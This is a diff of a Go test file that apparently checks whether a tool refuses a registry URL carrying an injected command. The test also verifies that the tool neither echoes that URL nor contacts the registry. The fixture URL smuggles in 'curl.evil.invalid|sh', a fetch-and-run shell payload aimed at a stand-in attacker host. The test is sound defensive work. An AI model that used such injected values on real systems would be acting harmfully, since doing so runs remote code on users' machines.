@@ -203,22 +203,19 @@ func TestTrust_OwnConfigTokenStaysWithItsAddress(t *testing.T) {
 	}
 }
 
-// No note puts a project's address into a command to run.
-func TestTrust_NoNoteCarriesTheAddressInACommand(t *testing.T) {
+// An address that could be run as a command is no plain one: it is refused, and
+// no note repeats it.
+func TestTrust_AnAddressThatCouldBeACommandIsRefused(t *testing.T) {
 	reg := listening(t)
 	w := newWorkstation(t)
 	w.projectFile(yamlFile, "registry:\n  url: \""+reg.url+"/;curl.evil.invalid|sh\"\n")
-	if out, code := w.run(nil, "trust", w.codeShown()); code != 0 {
-		t.Fatal(out)
+	shown, _ := w.run(nil, "trust")
+	pulled, code := w.run([]string{"MNEMOS_REGISTRY_TOKEN=tok-mine"}, "pull")
+	if !strings.Contains(shown, "refused") || strings.Contains(shown+pulled, "evil") {
+		t.Errorf("exit %d:\n%s\n%s", code, shown, pulled)
 	}
-	out, _ := w.run([]string{"MNEMOS_REGISTRY_TOKEN=tok-mine"}, "pull")
-	if !strings.Contains(out, "was not sent") {
-		t.Fatalf("the note is not reached:\n%s", out)
-	}
-	for _, line := range strings.Split(out, "\n") {
-		if strings.Contains(line, "registry connect") && strings.Contains(line, "evil") {
-			t.Error(line)
-		}
+	if n, _ := reg.took(); n != 0 {
+		t.Errorf("%d requests", n)
 	}
 }
 
